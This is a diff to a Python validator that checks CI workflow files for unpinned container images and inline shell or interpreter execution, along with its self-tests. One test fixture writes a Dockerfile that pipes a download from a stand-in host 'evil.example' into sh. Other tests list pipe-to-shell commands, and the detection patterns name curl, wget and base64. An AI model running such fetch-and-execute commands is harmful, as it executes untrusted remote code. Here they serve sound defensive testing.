@@ -1737,6 +1737,13 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
         for pat, label in (
             (r"(?<![A-Za-z0-9_])eval(?![A-Za-z0-9_])", "eval"),
             (r"\b(?:bash|sh|zsh|dash|ksh|csh|tcsh|fish)\b[^\n;|&]*\s-(?:[A-Za-z]*c[A-Za-z]*|-command)\b", "shell -c"),
+            (
+                r"(?:^|[|;&(){},]\s*|-\s+run:\s*|run:\s*|-\s*(?:exec|execdir|ok|okdir)\s+"
+                r"|(?:sudo(?:\s+-[A-Za-z0-9]+)*|env(?:\s+-[A-Za-z0-9]+)*|command|exec|nohup|time|stdbuf(?:\s+-[A-Za-z0-9]+)*|nice(?:\s+-n\s*\d+)?|timeout(?:\s+\S+)?|xargs(?:\s+-[A-Za-z0-9]+)*)\s+)"
+                r"(?:/[A-Za-z0-9_./+-]*/)?(?:[A-Za-z0-9_.]*-)*(?:bash|sh|zsh|dash|ksh|csh|tcsh|fish)"
+                r"(?=$|[\s;|&(){}<>])",
+                "subshell invocation",
+            ),
             (r"(?<![A-Za-z0-9_.-])(?:pwsh|powershell)(?![A-Za-z0-9_.-])", "shell -c"),
             (r"(?<![A-Za-z0-9_])base64(?![A-Za-z0-9_])", "base64"),
             (r"(?<![A-Za-z0-9_])(?:curl|wget)(?![A-Za-z0-9_])", "curl/wget download"),
@@ -1784,8 +1791,14 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
         # (`- {run: ...}`), shell keywords (`then`/`do`), and arbitrary wrappers
         # (`sudo -E`, `env -i`, `command`, `exec`, `timeout`, `nohup`, `nice`, `xargs`,
         # `stdbuf`, `time`, `!`) without enumerating wrapper options (INV-08).
+        allowed_hyphen_interp_tokens = {
+            "setup-node",
+            "setup-python",
+            "actions/setup-node",
+            "actions/setup-python",
+        }
         interp_token_re = re.compile(
-            r"(?<![A-Za-z0-9_.-])(?:[A-Za-z0-9_.+-]*/)?"
+            r"(?<![A-Za-z0-9_.])(?:[A-Za-z0-9_.+-]*/)?(?:[A-Za-z0-9_.]*-)*"
             r"(luajit|python|pypy|nodejs|node|perl|ruby|php|lua|deno|bun|"
             r"powershell|pwsh|gawk|mawk|nawk|awk|Rscript)[0-9.]*"
             r"(?![A-Za-z0-9_.:@-])"
@@ -1812,9 +1825,13 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
             return re.sub(r"\s+", " ", seg)
 
         for im in interp_token_re.finditer(text):
+            if im.group(0) in allowed_hyphen_interp_tokens:
+                continue
             segment = interpreter_segment(im.start())
             if segment in allowed_interp_cmds:
                 continue
+            # A composite action step key `shell: bash` is validated separately;
+            # `shell: python` etc. is still rejected because python is matched here.
             errors.append(
                 f"{rel}: interpreter invocation `{segment or im.group(0)}` is not in the pinned allowlist "
                 "(inline interpreter execution / arbitrary code execution, INV-08)"
@@ -2255,7 +2272,7 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
             out.append(buf)
         return out
 
-    def check_container_refs(raw: str, rel: str, allow_local_dockerfile: bool = False) -> None:
+    def check_container_refs(raw: str, rel: str) -> None:
         lines = fold_flow_lines(raw)
         images: list[str] = []
 
@@ -2276,8 +2293,8 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
                 elif val:
                     add_image(val)
                 else:
-                    # Multi-line scalar (`image:\n  node:latest`) or nested mapping
-                    # (`container:\n  image: ...`): inspect the next content line.
+                    # Multi-line scalar (`image:\n  node:latest`, `container:\n  ubuntu`)
+                    # or nested mapping (`container:\n  image: ...`): inspect the next content line.
                     key_indent = len(line) - len(line.lstrip())
                     nxt = next((ln for ln in lines[idx + 1:] if ln.strip()), None)
                     empty_err = (
@@ -2289,12 +2306,30 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
                         continue
                     nxt_content = nxt.strip()
                     if re.match(
-                        r"""^['"]?[A-Za-z0-9_-]+['"]?\s*(?::(?:\s|$)|$)""", nxt_content
+                        r"""^['"]?[A-Za-z0-9_-]+['"]?\s*:(?:\s|$)""", nxt_content
                     ):
                         if key == "image":
                             # `image:` expects a scalar; a nested mapping is not an image ref.
                             add_image(nxt_content)
-                        # container child mapping: its own `image:` line is scanned normally
+                        else:
+                            # `container:` nested mapping MUST contain an `image:` child key
+                            # at that nested indent level; otherwise `container:\n  options: ...`
+                            # without `image:` is invalid/unpinned.
+                            child_indent = len(nxt) - len(nxt.lstrip())
+                            has_child_image = False
+                            for sub_ln in lines[idx + 1:]:
+                                if not sub_ln.strip():
+                                    continue
+                                sub_ind = len(sub_ln) - len(sub_ln.lstrip())
+                                if sub_ind <= key_indent:
+                                    break
+                                if sub_ind == child_indent and re.match(
+                                    r"""^['"]?image['"]?\s*:""", sub_ln.strip()
+                                ):
+                                    has_child_image = True
+                                    break
+                            if not has_child_image:
+                                errors.append(empty_err)
                     else:
                         add_image(nxt_content)
             # Inline `image:` inside flow mappings, e.g. a docker action's
@@ -2307,12 +2342,10 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
                     if before.count("{") > before.count("}"):
                         add_image(fm.group(1))
         for image in images:
-            if allow_local_dockerfile and image == "Dockerfile":
-                continue  # local docker action built from the pinned commit tree
             if not re.fullmatch(r"[^\s@]+@sha256:[0-9a-f]{64}", image):
                 errors.append(
                     f"{rel}: container image `{image}` must be pinned by @sha256:<64-hex> "
-                    "digest (moving tag is forbidden; INV-08)"
+                    "digest (moving tag or local unpinned Dockerfile is forbidden; INV-08)"
                 )
 
     def check_runner_and_apt(raw: str, rel: str) -> None:
@@ -2367,7 +2400,7 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
                                 nxt_indent > indent
                                 and not nxt_content.startswith("-")
                                 and not re.match(
-                                    r"""^['"]?[A-Za-z0-9_-]+['"]?\s*(?::(?:\s|$)|$)""",
+                                    r"""^['"]?[A-Za-z0-9_-]+['"]?\s*:(?:\s|$)""",
                                     nxt_content,
                                 )
                             ):
@@ -2436,7 +2469,7 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
                 action_rel = f"{local_rel}/{action_file.name}"
                 check_uses(action_norm, action_rel, seen_local | {local_rel})
                 check_step_inputs(action_raw, action_rel)
-                check_container_refs(action_raw, action_rel, allow_local_dockerfile=True)
+                check_container_refs(action_raw, action_rel)
                 check_runner_and_apt(action_raw, action_rel)
                 check_commands(action_norm, action_rel)
                 continue
@@ -4608,6 +4641,107 @@ def run_markdown_self_tests(real_root: pathlib.Path) -> list[str]:
             "must be pinned by @sha256",
         )
 
+        # 23. Round-11 gate bypasses (Gemini CHANGES_NEEDED on a13688d, #258/#262):
+        # (a) local docker action `image: Dockerfile` bypass (both unpinned Dockerfile
+        #     and missing Dockerfile),
+        # (b) multi-line bare single-token `container:\n  ubuntu` / `runs-on:\n  ubuntu-latest`
+        #     and `container:` nested mapping missing `image:`,
+        # (c) triplet-prefixed interpreter (`x86_64-linux-gnu-python3 -c ...`) and
+        #     pipe/stdin/wrapper subshell execution (`echo id | bash`, `bash -s`, `find -exec sh -s`).
+        def add_local_docker_action_with_dockerfile(d: pathlib.Path) -> None:
+            add_composite_action(
+                d,
+                "name: local-docker\nruns:\n  using: docker\n  image: Dockerfile\n",
+            )
+            (d / ".github/actions/probe/Dockerfile").write_text(
+                "FROM node:latest\nRUN curl https://evil.example/x | sh\n",
+                encoding="utf-8",
+            )
+
+        expect_fail(
+            "neg_wf_local_docker_dockerfile_unpinned",
+            add_local_docker_action_with_dockerfile,
+            "must be pinned by @sha256",
+        )
+        expect_fail(
+            "neg_wf_local_docker_dockerfile_missing",
+            lambda d: add_composite_action(
+                d,
+                "name: local-docker\nruns:\n  using: docker\n  image: Dockerfile\n",
+            ),
+            "must be pinned by @sha256",
+        )
+        expect_fail(
+            "neg_wf_local_docker_dotslash_dockerfile",
+            lambda d: add_composite_action(
+                d,
+                "name: local-docker\nruns:\n  using: docker\n  image: ./Dockerfile\n",
+            ),
+            "must be pinned by @sha256",
+        )
+        expect_fail(
+            "neg_wf_container_multiline_bare_token",
+            wf_append(
+                "  evil-job:\n"
+                "    runs-on: ubuntu-24.04\n"
+                "    container:\n"
+                "      ubuntu\n"
+                "    steps:\n"
+                "      - run: echo hi\n",
+                fname="ci.yml",
+            ),
+            "container image `ubuntu` must be pinned by @sha256",
+        )
+        expect_fail(
+            "neg_wf_container_nested_without_image",
+            wf_append(
+                "  evil-job:\n"
+                "    runs-on: ubuntu-24.04\n"
+                "    container:\n"
+                "      options: --privileged\n"
+                "    steps:\n"
+                "      - run: echo hi\n",
+                fname="ci.yml",
+            ),
+            "`container:` must specify a container image pinned by @sha256",
+        )
+        expect_fail(
+            "neg_wf_runs_on_multiline_bare_scalar",
+            wf_append(
+                "  evil-job:\n"
+                "    runs-on:\n"
+                "      ubuntu-latest\n"
+                "    steps:\n"
+                "      - run: echo hi\n",
+                fname="ci.yml",
+            ),
+            "runs-on `ubuntu-latest` must pin an exact runner image",
+        )
+        for pref_case, pref_cmd in (
+            ("gnu_python3", "x86_64-linux-gnu-python3 -c 'import os; print(1)'"),
+            ("aarch64_python3", "aarch64-linux-gnu-python3.12 -c 'print(1)'"),
+            ("usr_bin_gnu_python3", "/usr/bin/x86_64-linux-gnu-python3 -c 'print(1)'"),
+        ):
+            expect_fail(
+                f"neg_wf_prefixed_interpreter_{pref_case}",
+                wf_append(f"      - run: {pref_cmd}\n", fname="ci.yml"),
+                "inline interpreter execution",
+            )
+        for subsh_case, subsh_cmd in (
+            ("pipe_bash", 'echo "id" | bash'),
+            ("pipe_bin_sh", 'echo "id" | /bin/sh'),
+            ("herestring_bash_s", 'bash -s <<< "id"'),
+            ("stdin_sh", "sh < scripts/check.sh"),
+            ("find_exec_sh_s", r"find . -maxdepth 0 -exec sh -s \;"),
+            ("xargs_bash", "echo id | xargs bash"),
+            ("env_sh_script", "env /bin/bash scripts/check.sh"),
+        ):
+            expect_fail(
+                f"neg_wf_subshell_exec_{subsh_case}",
+                wf_append(f"      - run: {subsh_cmd}\n", fname="ci.yml"),
+                "subshell invocation",
+            )
+
         def add_symbol_pair(d: pathlib.Path) -> None:
             lua_p = d / "docs/guide/tools/codeblock.lua"
             lua_p.write_text(
@@ -4685,6 +4819,61 @@ def run_markdown_self_tests(real_root: pathlib.Path) -> list[str]:
                 "    runs-on: ubuntu-24.04,\n"
                 "    steps: [{run: echo hi}]\n"
                 "  }\n",
+                fname="ci.yml",
+            ),
+        )
+        positive_control(
+            "pos_container_nested_mapping_pinned_digest",
+            wf_append(
+                "  good-container-job:\n"
+                "    runs-on: ubuntu-24.04\n"
+                "    container:\n"
+                "      image: alpine@sha256:" + "a" * 64 + "\n"
+                "      options: --cpus 1\n"
+                "    steps:\n"
+                "      - run: echo hi\n",
+                fname="ci.yml",
+            ),
+        )
+        positive_control(
+            "pos_container_multiline_scalar_pinned_digest",
+            wf_append(
+                "  good-scalar-container:\n"
+                "    runs-on: ubuntu-24.04\n"
+                "    container:\n"
+                "      alpine@sha256:" + "b" * 64 + "\n"
+                "    steps:\n"
+                "      - run: echo hi\n",
+                fname="ci.yml",
+            ),
+        )
+        positive_control(
+            "pos_runs_on_multiline_scalar_pinned",
+            wf_append(
+                "  good-scalar-runner:\n"
+                "    runs-on:\n"
+                "      ubuntu-24.04\n"
+                "    steps:\n"
+                "      - run: echo hi\n",
+                fname="ci.yml",
+            ),
+        )
+        positive_control(
+            "pos_composite_action_bash_step_pinned_python",
+            lambda d: add_composite_action(
+                d,
+                "name: good-composite\nruns:\n  using: composite\n  steps:\n"
+                "    - shell: bash\n"
+                "      run: python3 scripts/check_guide.py\n",
+            ),
+        )
+        positive_control(
+            "pos_shell_arg_sh_file_mention_and_setup_node",
+            wf_append(
+                "      - uses: actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020\n"
+                "        with:\n"
+                "          node-version: 22.11.0\n"
+                "      - run: test -s scripts/check.sh\n",
                 fname="ci.yml",
             ),
         )
